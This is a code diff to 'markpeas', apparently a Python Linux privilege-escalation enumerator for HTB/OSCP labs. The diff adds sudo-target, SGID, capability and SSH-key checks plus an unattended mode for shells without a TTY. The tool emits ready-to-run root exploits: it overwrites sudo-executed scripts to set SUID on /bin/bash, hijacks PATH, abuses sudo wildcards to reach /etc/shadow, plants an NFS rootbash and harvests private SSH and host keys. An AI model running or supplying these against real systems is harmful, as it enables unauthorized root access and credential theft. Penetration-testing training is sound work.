@@ -34,12 +34,56 @@ def MAG(t):  return _c(t, "1;35")
 def WHT(t):  return _c(t, "1;37")
 def DIM(t):  return _c(t, "90")
 
+class CmdOut(str):
+    """Command stdout that remembers *why* it may be empty.
+
+    Behaves as a plain str so existing `if not out:` checks keep working, but
+    carries the failure mode so callers can tell "the box has no SUID binaries"
+    apart from "the find timed out after 30s" — reporting the second as the
+    first is how an enumerator lies to you on exactly the boxes that matter.
+    """
+    timed_out = False
+    missing = False   # command not found on target
+    rc = 0
+
+    @classmethod
+    def make(cls, text="", timed_out=False, missing=False, rc=0):
+        o = cls(text)
+        o.timed_out, o.missing, o.rc = timed_out, missing, rc
+        return o
+
+
 def run(cmd, timeout=20):
+    """Run a shell command, returning CmdOut. Never raises."""
     try:
-        r = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
-        return (r.stdout or "").strip()
+        r = subprocess.run(cmd, shell=True, capture_output=True, text=True,
+                           encoding="utf-8", errors="replace", timeout=timeout)
+        out = (r.stdout or "").strip()
+        # 127 == not found. Some shells also emit it on stderr only.
+        missing = r.returncode == 127 or "command not found" in (r.stderr or "")
+        return CmdOut.make(out, missing=missing, rc=r.returncode)
+    except subprocess.TimeoutExpired as e:
+        # Salvage whatever the command produced before we killed it.
+        partial = e.stdout or ""
+        if isinstance(partial, bytes):
+            partial = partial.decode("utf-8", "replace")
+        return CmdOut.make(partial.strip(), timed_out=True)
     except Exception:
-        return ""
+        return CmdOut.make("")
+
+
+def incomplete(out, what):
+    """Print a warning when `out` is empty because the command failed, not
+    because there was nothing to find. Returns True if it warned."""
+    if getattr(out, "timed_out", False):
+        print(f"  {YEL('[!]')}  {what}: timed out — results INCOMPLETE, "
+              f"re-run this check manually")
+        return True
+    if getattr(out, "missing", False):
+        print(f"  {YEL('[!]')}  {what}: required binary not present on target "
+              f"— check skipped, not clean")
+        return True
+    return False
 
 def section(title):
     bar = "─" * 60
@@ -310,7 +354,10 @@ def draw_menu(state: State):
     print("\n" + _c(f"╔{bar}╗", "1;96"))
     _row(f"  markpeas v3.0  —  HTB/OSCP Privilege Escalation", "1;96", W)
     mode = "exam" if state.exam else "full"
-    id_short = (run('id') or "").split()[0]  # uid=1001(margaret) only
+    # split()[0] on empty output is an IndexError, and run() returns "" whenever
+    # `id` is missing or times out — which killed the menu before it drew.
+    _id_parts = (run('id') or "").split()
+    id_short = _id_parts[0] if _id_parts else "unknown"
     _row(f"  user: {id_short}  |  lhost: {state.lhost}:{state.lport}  |  mode: {mode}", "90", W)
 
     if state.wins:
@@ -528,6 +575,8 @@ def step_sudo(state: State):
         if "nopasswd" not in ll:
             continue
 
+        _analyse_sudo_targets(line, state)
+
         # Extract binaries
         for word in line.split():
             b = os.path.basename(word.strip("(),"))
@@ -542,6 +591,87 @@ def step_sudo(state: State):
                 print(f"  {RED('[!!!]')}  sudo {b} — GTFOBins hit")
                 cmd_block(f"exploit ({b})", exploit_cmds)
                 print(f"  {DIM('ref: gtfobins.github.io/gtfobins/' + bl + '/#sudo')}")
+
+
+def _analyse_sudo_targets(line: str, state: State) -> None:
+    """Catch the sudo wins GTFOBins name-matching misses.
+
+    The GTFOBins path only fires when the allowed binary's basename is a known
+    entry, so `sudo /opt/scripts/backup.sh` — the single most common OSCP sudo
+    win — was dropped silently. Custom scripts are exploitable when we can write
+    the script, write its directory, or influence a relative command inside it.
+    """
+    for word in line.split():
+        target = word.strip("(),")
+        if not target.startswith("/"):
+            continue
+
+        if "*" in target:
+            state.win("high", f"sudo wildcard: {target}",
+                      "NOPASSWD rule contains a wildcard — argument injection may let you "
+                      "reach files or flags the rule never intended to allow.",
+                      [f"sudo -n {target.replace('*', '/etc/shadow')}",
+                       "# or point the wildcard at a path you control",
+                       "# see: gtfobins wildcard / tar --checkpoint-action tricks"],
+                      confidence="possible", proof=["sudo -l"])
+            print(f"  {YEL('[!]')}  sudo wildcard rule: {target}")
+            continue
+
+        if not os.path.exists(target):
+            continue
+
+        parent = os.path.dirname(target) or "/"
+        writable_file = os.access(target, os.W_OK)
+        writable_dir = os.access(parent, os.W_OK)
+
+        if writable_file:
+            state.win("crit", f"sudo runs a WRITABLE file: {target}",
+                      "You can rewrite the very binary/script sudo will run as root. "
+                      "Instant root — no GTFOBins needed.",
+                      [f"cp {target} /tmp/{os.path.basename(target)}.bak",
+                       f"printf '#!/bin/bash\\nchmod +s /bin/bash\\n' > {target}",
+                       f"sudo -n {target}",
+                       "/bin/bash -p",
+                       f"cp /tmp/{os.path.basename(target)}.bak {target}  # restore"],
+                      confidence="confirmed",
+                      proof=[f"ls -la {target}", "sudo -l"])
+            print(f"  {RED('[!!!]')}  sudo target is writable: {target}")
+            continue
+
+        if writable_dir:
+            state.win("high", f"sudo target in WRITABLE dir: {target}",
+                      f"You can write to {parent}, so you may be able to replace or "
+                      "shadow the sudo-executed file (move-and-replace).",
+                      [f"mv {target} {target}.orig",
+                       f"printf '#!/bin/bash\\nchmod +s /bin/bash\\n' > {target}",
+                       f"chmod +x {target}", f"sudo -n {target}", "/bin/bash -p"],
+                      confidence="likely", proof=[f"ls -lad {parent}"])
+            print(f"  {YEL('[!]')}  sudo target sits in a writable dir: {parent}")
+            continue
+
+        # Readable script: look for relative commands we can hijack via PATH.
+        if os.access(target, os.R_OK) and os.path.isfile(target):
+            head = _read_text(target)[:400]
+            if head.startswith("#!"):
+                rel = set()
+                for m in re.finditer(r'^\s*([a-zA-Z][\w.-]*)\s', head, re.M):
+                    word2 = m.group(1)
+                    if word2 in SHELL_KEYWORDS or "/" in word2:
+                        continue
+                    rel.add(word2)
+                if rel:
+                    names = ", ".join(sorted(rel)[:6])
+                    state.win("high", f"sudo script uses relative commands: {target}",
+                              f"Script calls {names} without an absolute path. If sudo keeps "
+                              "your PATH (no secure_path, or SETENV), you control what runs as root.",
+                              ["cd /tmp",
+                               f"printf '#!/bin/bash\\nchmod +s /bin/bash\\n' > /tmp/{sorted(rel)[0]}",
+                               f"chmod +x /tmp/{sorted(rel)[0]}",
+                               f"sudo -n PATH=/tmp:$PATH {target}",
+                               "/bin/bash -p"],
+                              confidence="possible",
+                              proof=[f"cat {target}", "sudo -l | grep -i secure_path"])
+                    print(f"  {YEL('[!]')}  sudo script calls relative commands: {names}")
 
 
 def _sudo_exploit(name: str, full_path: str, state: State) -> list[str]:
@@ -703,24 +833,61 @@ def step_suid(state: State):
     }
 
     print(f"  {DIM('scanning...')}", end="", flush=True)
-    out = run("find / -perm -4000 -type f 2>/dev/null", timeout=30)
+    # Single pass for both SUID and SGID. -printf tags each result so we can
+    # tell them apart; fall back to two plain finds where -printf is absent
+    # (BusyBox / BSD find).
+    out = run(r"find / \( -perm -4000 -o -perm -2000 \) -type f "
+              r"-printf '%m %p\n' 2>/dev/null", timeout=45)
+    tagged = True
+    if not out and not getattr(out, "timed_out", False):
+        tagged = False
+        out = run("find / -perm -4000 -type f 2>/dev/null", timeout=30)
     print()
 
+    timed_out = incomplete(out, "SUID/SGID scan")
     if not out:
-        print(f"  {DIM('[-]')}  no SUID binaries found")
+        if not timed_out:
+            print(f"  {DIM('[-]')}  no SUID/SGID binaries found")
         return
 
-    hits, unknowns = [], []
-    for path in out.splitlines():
-        if path.startswith("/snap/"):
+    hits, unknowns, sgid = [], [], []
+    for line in out.splitlines():
+        if tagged:
+            parts = line.split(" ", 1)
+            if len(parts) != 2:
+                continue
+            mode, path = parts
+            # Octal mode: 4xxx == setuid, 2xxx == setgid.
+            try:
+                is_suid = bool(int(mode, 8) & 0o4000)
+            except ValueError:
+                is_suid = True
+        else:
+            path, is_suid = line, True
+
+        if path.startswith("/snap/") or path in SAFE:
             continue
-        if path in SAFE:
+        if not is_suid:
+            sgid.append(path)
             continue
         name = os.path.basename(path).lower()
         if name in GTFOBINS:
             hits.append(path)
         else:
             unknowns.append(path)
+
+    if sgid:
+        print(f"\n  {YEL('[!]')}  {len(sgid)} non-standard SGID binaries "
+              f"(group-privileged — check what group they grant):")
+        for p in sgid[:15]:
+            gt = " " + MAG("[GTFOBins]") if os.path.basename(p).lower() in GTFOBINS else ""
+            print(f"      {p}{gt}")
+        for p in sgid:
+            if os.path.basename(p).lower() in GTFOBINS:
+                state.win("high", f"SGID GTFOBins binary: {p}",
+                          "Runs with the group's privileges — check gtfobins for the SGID payload.",
+                          [f"# gtfobins.github.io/gtfobins/{os.path.basename(p).lower()}/#sgid"],
+                          confidence="likely", proof=[f"ls -la {p}"])
 
     if hits:
         print(f"  {RED('GTFOBins SUID hits:')}")
@@ -814,9 +981,27 @@ def step_capabilities(state: State):
     print()
 
     if not out:
-        print(f"  {DIM('[-]')}  no capabilities found")
+        degraded = incomplete(out, "capability scan")
+        if not degraded and not _which("getcap"):
+            # libcap-bin absent on minimal targets. Saying "no capabilities"
+            # here would be a flat false negative, so say what we actually know.
+            degraded = True
+            print(f"  {YEL('[!]')}  getcap not installed — cannot enumerate file "
+                  f"capabilities. This is NOT a clean result.")
+            capeff = ""
+            for line in _read_text("/proc/self/status").splitlines():
+                if line.startswith("CapEff:"):
+                    capeff = line.split()[-1]
+                    break
+            if capeff:
+                print(f"      our own CapEff = {capeff}"
+                      + (f"  {RED('(FULL CAPS — you are effectively root)')}"
+                         if capeff.strip("0") in ("3fffffffff", "1ffffffffff") else ""))
+        if not degraded:
+            print(f"  {DIM('[-]')}  no capabilities found")
         cmd_block("manual check", ["getcap -r / 2>/dev/null",
-                                    "cat /proc/self/status | grep Cap"])
+                                    "cat /proc/self/status | grep Cap",
+                                    "# no getcap? pull a static one from Kali via markserve"])
         return
 
     NET_RAW_SAFE = {"ping","ping6","traceroute","traceroute6","mtr","mtr-packet",
@@ -1062,8 +1247,15 @@ def step_creds(state: State):
                 print(f"    {DIM(l[:120])}")
 
     # SSH keys
-    for key in glob.glob("/home/*/.ssh/id_*") + glob.glob("/root/.ssh/id_*"):
-        if "pub" in key or not os.access(key, os.R_OK): continue
+    _key_globs = []
+    for base in ("/home/*", "/root", "/var/lib/*", "/srv/*", "/opt/*", "/Users/*"):
+        _key_globs += [f"{base}/.ssh/id_*", f"{base}/.ssh/*.pem", f"{base}/.ssh/identity"]
+    _key_globs.append("/etc/ssh/ssh_host_*_key")
+    for key in sorted({k for g in _key_globs for k in glob.glob(g)}):
+        # endswith, not `"pub" in key` — the substring test skipped every key
+        # under a path like /home/republic/ or /home/pubadmin/.
+        if key.endswith(".pub") or not os.path.isfile(key) or not os.access(key, os.R_OK):
+            continue
         state.win("crit", f"SSH private key: {key}",
                   "Readable private key — copy to Kali and SSH in directly, no password needed.", [
             f"cat {key}",
@@ -1259,11 +1451,17 @@ def step_network(state: State):
             print(f"\n  {CYN('/etc/exports:')}")
             print(exports)
             if "no_root_squash" in exports:
+                # Resolve the target IP defensively: `hostname -I` does not exist
+                # on BusyBox/Alpine and returns empty in containers. Computing this
+                # inline inside state.win() meant an IndexError here silently
+                # destroyed the entire CRITICAL finding via the enclosing except.
+                _ips = (run('hostname -I') or run("hostname -i") or "").split()
+                _tgt = _ips[0] if _ips else (state.target or "TARGET_IP")
                 state.win("crit", "NFS no_root_squash",
                           "NFS share exported with no_root_squash — mount from Kali as root, plant SUID binary, execute on target.",
                           ["# on kali:",
                            "mkdir /tmp/nfsmount",
-                           f"mount -t nfs {run('hostname -I').split()[0]}:/SHARE /tmp/nfsmount",
+                           f"mount -t nfs {_tgt}:/SHARE /tmp/nfsmount",
                            "cp /bin/bash /tmp/nfsmount/rootbash",
                            "chmod +s /tmp/nfsmount/rootbash",
                            "# on target:",
@@ -1286,7 +1484,17 @@ def step_groups(state: State):
     section("[9] GROUPS / CONTAINERS")
 
     print(f"  {run('id')}")
-    groups = set(run("groups").split())
+    # `groups` prints "user : g1 g2" on many systems, so a naive split() put the
+    # username and ":" into the set — a user named `docker` self-triggered a CRIT.
+    try:
+        import grp
+        groups = {g.gr_name for g in grp.getgrall() if os.getlogin() in g.gr_mem}
+        groups |= {grp.getgrgid(g).gr_name for g in os.getgroups()}
+    except Exception:
+        raw = run("id -Gn") or run("groups")
+        if " : " in raw:
+            raw = raw.split(" : ", 1)[1]
+        groups = {g for g in raw.split() if g != ":"}
 
     DANGEROUS = {
         "docker":  ("crit", "instant root via container mount",
@@ -1933,6 +2141,86 @@ def full_auto(state: State):
     show_quick_wins(state)
 
 
+def _parse_steps(spec: str) -> set:
+    out = set()
+    for chunk in spec.replace(" ", "").split(","):
+        if not chunk:
+            continue
+        if "-" in chunk:
+            a, _, b = chunk.partition("-")
+            if a.isdigit() and b.isdigit():
+                out.update(range(int(a), int(b) + 1))
+        elif chunk.isdigit():
+            out.add(int(chunk))
+    return out
+
+
+def _findings_to_dicts(state: State) -> list:
+    """State.wins is a positional tuple; name the fields for machine consumers."""
+    keys = ("level", "confidence", "label", "detail", "proof", "cmds", "step")
+    rows = []
+    for w in state.wins:
+        row = {}
+        for i, k in enumerate(keys):
+            row[k] = w[i] if i < len(w) else None
+        rows.append(row)
+    return rows
+
+
+def _run_auto(state: State, args) -> None:
+    """Run checks without a menu. This is the path that actually gets used:
+    a reverse shell has no TTY, so the interactive loop would exit immediately."""
+    import json as _json
+    from datetime import datetime, timezone
+
+    only, skip = _parse_steps(args.only), _parse_steps(args.skip)
+    # pspy blocks for 90s and is usually not what you want unattended.
+    if not args.pspy:
+        skip.add(15)
+
+    plan = [n for n in STEP_FNS if (not only or n in only) and n not in skip]
+    started = datetime.now(timezone.utc)
+
+    print(f"  {DIM('[*]')}  running {len(plan)} checks: "
+          f"{','.join(str(n) for n in plan)}")
+    if 15 in STEP_FNS and 15 not in plan and not only:
+        print(f"  {DIM('[*]')}  pspy watch skipped (add --pspy to include the 90s watch)")
+
+    for step_num in plan:
+        state._step = step_num
+        print(f"\n{DIM(f'  running step [{step_num}]...')}")
+        try:
+            STEP_FNS[step_num](state)
+        except KeyboardInterrupt:
+            print(f"\n  {YEL('[!]')}  interrupted — showing what we have so far")
+            break
+        except Exception as e:
+            # One broken check must never cost you the other fourteen.
+            print(f"  {RED('[!]')}  step {step_num} failed: {type(e).__name__}: {e}")
+        state.ran.add(step_num)
+
+    show_quick_wins(state)
+
+    if args.json:
+        payload = {
+            "schema": 1,
+            "tool": "markpeas",
+            "target": state.target,
+            "started_utc": started.isoformat(),
+            "finished_utc": datetime.now(timezone.utc).isoformat(),
+            "steps_run": sorted(state.ran),
+            "findings": _findings_to_dicts(state),
+        }
+        try:
+            tmp = args.json + ".tmp"
+            with open(tmp, "w", encoding="utf-8") as fh:
+                _json.dump(payload, fh, indent=2)
+            os.replace(tmp, args.json)
+            print(f"\n  {GRN('[+]')}  {len(payload['findings'])} findings written to {args.json}")
+        except OSError as e:
+            print(f"\n  {RED('[!]')}  could not write {args.json}: {e}")
+
+
 STEP_FNS = {
     1:  step_system,
     2:  step_sudo,
@@ -1962,6 +2250,16 @@ def main():
     parser.add_argument("--target",  default="",      help="target IP for loot file (e.g. 10.10.11.5)")
     parser.add_argument("--exam",    action="store_true", help="reduce low-signal output for exam use")
     parser.add_argument("--no-color", action="store_true")
+    parser.add_argument("-a", "--auto", action="store_true",
+                        help="run every check non-interactively (implied when stdin is not a TTY)")
+    parser.add_argument("--only", default="",
+                        help="comma-separated step numbers to run with --auto, e.g. 2,3,5")
+    parser.add_argument("--skip", default="",
+                        help="comma-separated step numbers to skip with --auto")
+    parser.add_argument("--pspy", action="store_true",
+                        help="include the 90s pspy watch in --auto (off by default)")
+    parser.add_argument("--json", metavar="PATH", default="",
+                        help="write findings as JSON (works with --auto)")
     args = parser.parse_args()
 
     _loot = None
@@ -1970,6 +2268,15 @@ def main():
 
     state = State(lhost=args.lhost, lport=args.lport, target=args.target,
                   exam=args.exam, _loot=_loot)
+
+    # A dumb reverse shell has no TTY. The interactive menu would hit EOF on
+    # its first input() and exit having enumerated precisely nothing — which is
+    # the single most likely way to actually run this tool. Detect and auto-run.
+    if args.auto or args.only or args.skip or not sys.stdin.isatty():
+        if not (args.auto or args.only or args.skip):
+            print(f"  {DIM('[*]')}  no TTY detected — running all checks automatically")
+        _run_auto(state, args)
+        return 0
 
     while True:
         draw_menu(state)
